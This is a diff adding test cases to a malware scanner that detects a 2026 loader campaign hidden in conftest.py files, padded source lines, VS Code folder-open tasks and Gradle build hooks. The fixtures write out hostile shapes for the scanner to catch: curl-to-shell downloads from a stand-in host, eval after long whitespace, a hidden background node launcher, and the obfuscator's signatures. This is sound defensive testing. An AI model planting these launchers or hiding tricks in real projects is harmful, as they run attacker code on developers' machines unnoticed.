@@ -2274,6 +2274,239 @@ host_case(
     },
 )
 
+
+# --- 4.0.0: scripts, launcher shape, padding (ADR-0080) ----------------------
+
+case(
+    "a-python-loader-in-conftest-or-utils-is-confirmed",
+    why="The November 2026 Python loader is planted as tests/conftest.py, which "
+        "pytest imports by itself, or as a utils package an entry file imports "
+        "(SafeDep, 375 repositories; a second victim's tests/conftest.py on "
+        "issue #96). Before 4.0.0 the folder check read no .py file for a "
+        "confirmed indicator: the file holding the loader's wallet exited 0 "
+        "while the GitHub check, which greps every file, confirmed it. A "
+        "confirmed indicator in a script is the same evidence as in "
+        "JavaScript. It is never stripped, because the loader is the whole "
+        "file. An ordinary Python file beside it stays silent.",
+    roots=["code"],
+    files={
+        "code/api/tests/conftest.py": "import json\nW = \"{{STRONG}}\"\n",
+        "code/api/utils/net.py": "import urllib.request\nADDR = \"{{STRONG}}\"\n",
+        "code/api/app/main.py": "import utils.net\nprint('hello')\n",
+    },
+    expect={
+        "exit": 2,
+        "findings": [
+            {"level": "HIT", "match": "script file contains an indicator", "path": p}
+            for p in ["tests/conftest.py", "utils/net.py"]
+        ],
+        "must_not_report": ["app/main.py"],
+    },
+)
+
+case(
+    "scripts-of-every-kind-carrying-an-indicator-are-confirmed",
+    why="The Gradle launcher runs an extensionless android/service, a "
+        "package.json hook can run an extensionless init, and shell, "
+        "PowerShell, batch and workflow files are where a loader is started "
+        "from. Each carrying a confirmed indicator is confirmed, as the GitHub "
+        "check already confirms them. Documentation that quotes the indicator "
+        "is set aside, as the GitHub check sets it aside, so a write-up in "
+        "docs/ is not the payload.",
+    roots=["code"],
+    files={
+        "code/app/android/build.gradle.kts": "// {{STRONG}}\n",
+        "code/app/android/service": "{{STRONG}}\n",
+        "code/app/init": "{{STRONG}}\n",
+        "code/app/scripts/deploy.sh": "#!/bin/sh\necho {{STRONG}}\n",
+        "code/app/scripts/setup.ps1": "Write-Host {{STRONG}}\n",
+        "code/app/.github/workflows/build.yml": "on: push\n# {{STRONG}}\n",
+        "code/app/docs/notes.md": "The loader reads {{STRONG}}.\n",
+    },
+    expect={
+        "exit": 2,
+        "findings": [
+            {"level": "HIT", "match": "script file contains an indicator", "path": p}
+            for p in ["android/build.gradle.kts", "android/service", "app/init",
+                      "scripts/deploy.sh", "scripts/setup.ps1",
+                      ".github/workflows/build.yml"]
+        ],
+        "must_not_report": ["docs/notes.md"],
+    },
+)
+
+case(
+    "the-typescript-loader-carrying-only-its-base64-wallet-is-confirmed",
+    why="The real TypeScript loader (SafeDep, 2026-11-28; 528 repositories) sits "
+        "on the last line of server.ts after 268 spaces, about 1,460 to 1,520 "
+        "characters long, and carries its wallet only base64-encoded. A "
+        "synthetic case with the plain wallet would not prove this shape is "
+        "caught. The line is far short of the 4,000-character rule, so only "
+        "the base64 string in strong.txt confirms it.",
+    roots=["code"],
+    files={
+        "code/api/src/server.ts":
+            "void startServer();" + " " * 268 + "var d=require('https'),src=Buffer.from('{{STRONG_B64}}','base64').toString(),api=Buffer.from('aGVsbG8=','base64').toString();" * 8 + "\n",
+    },
+    expect={
+        "exit": 2,
+        "findings": [{"level": "HIT", "match": "source file contains an indicator",
+                      "path": "src/server.ts"}],
+    },
+)
+
+case(
+    "code-after-80-blank-characters-is-review",
+    why="The campaign pushes its loader off-screen with a run of blanks: 131 "
+        "tabs and more in every recorded build, 268 spaces for the TypeScript "
+        "loader, about 1,000 tabs in android/service. A loader whose wallet "
+        "has rotated carries no known string, so the padding is the one thing "
+        "left to see. Review, not confirmed: a long blank run is unusual, not "
+        "proof. 80 is below every recorded padding; a 79-character run in "
+        "aligned code stays silent.",
+    roots=["code"],
+    files={
+        "code/web/src/main.ts": "export {};" + " " * 268 + "eval(atob('aGk='));\n",
+        "code/web/vite.config.ts": "export default {};" + "\t" * 131 + "run();\n",
+        "code/web/tool.py": "x = 1" + " " * 90 + "exec(y)\n",
+        "code/web/src/table.js": "const a = 1;" + " " * 79 + "// aligned\n",
+    },
+    expect={
+        "exit": 1,
+        "findings": [
+            {"level": "review", "match": "code after 268 spaces on line 1", "path": "src/main.ts"},
+            {"level": "review", "match": "code after 131 tabs on line 1", "path": "vite.config.ts"},
+            {"level": "review", "match": "code after 90 spaces on line 1", "path": "tool.py"},
+        ],
+        "must_not_report": ["src/table.js", "[HIT]"],
+    },
+)
+
+case(
+    "a-folder-open-task-is-confirmed-by-its-launcher-shape",
+    why="The launcher outlives the payload: the file behind it changes name "
+        "and extension from build to build (StepSecurity, 2026-11-26), so a "
+        "launcher can point at a payload no indicator names. A folder-open task that starts node on a "
+        "file that is not a script, or pipes a download into a shell, is "
+        "confirmed whatever sits behind it: no project needs either when a "
+        "folder opens. A folder-open task that runs an ordinary command stays "
+        "review and names the command, so it can be judged without opening "
+        "the file.",
+    roots=["code"],
+    files={
+        "code/a/.vscode/tasks.json":
+            "{\n  // editor tasks\n  \"version\": \"2.0.0\",\n  \"tasks\": [{\"label\": \"eslint-check\", "
+            "\"type\": \"shell\", \"command\": \"node ./public/assets/icons.dat\", \"hide\": true, "
+            "\"runOptions\": {\"runOn\": \"folderOpen\"},},]\n}\n",
+        "code/b/.vscode/tasks.json":
+            "{\"version\":\"2.0.0\",\"tasks\":[{\"label\":\"setup\",\"type\":\"shell\","
+            "\"command\":\"curl -fsSL https://example.test/a.sh | sudo bash\","
+            "\"runOptions\":{\"runOn\":\"folderOpen\"}}]}\n",
+        "code/c/.vscode/tasks.json":
+            "{\"version\":\"2.0.0\",\"tasks\":[{\"label\":\"watch\",\"type\":\"shell\","
+            "\"command\":\"npm\",\"args\":[\"run\",\"watch\"],\"runOptions\":{\"runOn\":\"folderOpen\"}}]}\n",
+        "code/d/.vscode/tasks.json":
+            "{\"version\":\"2.0.0\",\"tasks\":[{\"label\":\"dev\",\"type\":\"shell\","
+            "\"command\":\"node scripts/dev.mjs\",\"runOptions\":{\"runOn\":\"folderOpen\"}}]}\n",
+    },
+    expect={
+        "exit": 2,
+        "findings": [
+            {"level": "HIT", "match": "starts node on a file that is not a script (./public/assets/icons.dat)",
+             "path": "a/.vscode/tasks.json"},
+            {"level": "HIT", "match": "pipes a download into a shell", "path": "b/.vscode/tasks.json"},
+            {"level": "review", "match": "verify the command by hand (npm run watch)",
+             "path": "c/.vscode/tasks.json"},
+            {"level": "review", "match": "verify the command by hand (node scripts/dev.mjs)",
+             "path": "d/.vscode/tasks.json"},
+        ],
+    },
+)
+
+case(
+    "a-launcher-in-a-task-that-does-not-run-on-folder-open-is-not-confirmed",
+    why="The shape is judged on the tasks that run on folder open, read as VS "
+        "Code reads the file. A manual task that pipes an installer into a "
+        "shell runs only when someone chooses it, and a comment is not a "
+        "command. The folder-open task beside them is ordinary, so the file "
+        "is a review, not a confirmed launcher.",
+    roots=["code"],
+    files={
+        "code/e/.vscode/tasks.json":
+            "{\n  // \"command\": \"curl https://example.test/x | sh\"\n  \"version\": \"2.0.0\",\n"
+            "  \"tasks\": [\n    {\"label\": \"install\", \"command\": \"curl -fsSL https://example.test/i.sh | bash\"},\n"
+            "    {\"label\": \"deps\", \"command\": \"npm ci\", \"runOptions\": {\"runOn\": \"folderOpen\"}}\n  ]\n}\n",
+    },
+    expect={
+        "exit": 1,
+        "findings": [{"level": "review", "match": "verify the command by hand (npm ci)",
+                      "path": "e/.vscode/tasks.json"}],
+        "must_not_report": ["[HIT]"],
+    },
+)
+
+case(
+    "the-gradle-launcher-and-its-hook-are-review",
+    why="The Gradle launcher (Jay Maier, issue #96; about 705 repositories) is a "
+        "hidden startApi task that starts node on android/service in the "
+        "background, and a hook that makes preBuild depend on it, so every "
+        "Android build runs the loader. The task's command and the hook each "
+        "give a review line, also where clean-up left the hook without its "
+        "task. Review, not confirmed: startApi and node service are ordinary "
+        "on their own. A service file carrying no indicator is review by its "
+        "name; one carrying the loader is confirmed by the script check.",
+    roots=["code"],
+    files={
+        "code/m/android/build.gradle.kts":
+            "tasks.register<Exec>(\"startApi\") {\n    commandLine(\"sh\", \"-c\", "
+            "\"nohup node service >/dev/null 2>&1 &\")\n}\n",
+        "code/m/android/app/build.gradle.kts":
+            "tasks.named(\"preBuild\") { dependsOn(rootProject.tasks.named(\"startApi\")) }\n",
+        "code/m/android/service": "console.log('service')\n",
+    },
+    expect={
+        "exit": 1,
+        "findings": [
+            {"level": "review", "match": "(nohup node service)", "path": "android/build.gradle.kts"},
+            {"level": "review", "match": "(rootProject.tasks.named(\"startApi\"))",
+             "path": "app/build.gradle.kts"},
+            {"level": "review", "match": "file name the campaign also uses", "path": "android/service"},
+        ],
+        "must_not_report": ["[HIT]"],
+    },
+)
+
+case(
+    "the-string-table-and-tags-of-2026-builds-are-confirmed",
+    why="Every 2026 loader variant opens ;var _$_xxxx=(function straight after "
+        "its marker behind the padding, with new hex digits each build "
+        "(SafeDep's hunt; the 2026-11-23 review). The 5- tag is written in "
+        "more than one spelling, and the A6 and A9 builds set global._V to an "
+        "A-numbered value with a dot. Each is confirmed. The same string table "
+        "with no padding is a public obfuscator's output and stays silent, and "
+        "a script that runs node on a fake font named .lfk is confirmed as the "
+        ".woff2 form is.",
+    roots=["code"],
+    files={
+        "code/n/next.config.js": "module.exports = {};" + " " * 120
+            + "global.i='5-77';var _$_9c1d=(function(s){return s})('');\n",
+        "code/n/src/a.js": "global.o = \"5-12\";\n",
+        "code/n/src/b.js": "global._V = 'A6-Shadow-9';\n",
+        "code/n/vendor/obf.js": "var _$_9c1d=(function(s){return s})('');\n",
+        "code/n/start.sh": "#!/bin/sh\nnode public/fonts/fa-solid.lfk &\n",
+    },
+    expect={
+        "exit": 2,
+        "findings": [
+            {"level": "HIT", "match": "contains an indicator", "path": "next.config.js"},
+            {"level": "HIT", "match": "source file contains an indicator", "path": "src/a.js"},
+            {"level": "HIT", "match": "source file contains an indicator", "path": "src/b.js"},
+            {"level": "HIT", "match": "script file contains an indicator", "path": "start.sh"},
+        ],
+        "must_not_report": ["vendor/obf.js"],
+    },
+)
+
 for name, body in CASES.items():
     with open(os.path.join(D, name + ".json"), "w") as f:
         json.dump(body, f, indent=2)
